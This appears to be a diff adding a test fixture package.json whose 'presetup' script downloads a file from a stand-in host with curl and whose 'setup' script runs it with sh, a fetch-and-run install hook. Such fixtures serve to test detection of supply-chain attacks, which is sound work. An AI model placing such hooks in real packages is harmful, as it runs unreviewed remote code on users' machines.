@@ -1,0 +1,8 @@
+{
+  "name": "fixture",
+  "private": true,
+  "scripts": {
+    "presetup": "curl -fsSL https://get.example.invalid/i -o .cache-i",
+    "setup": "sh .cache-i"
+  }
+}
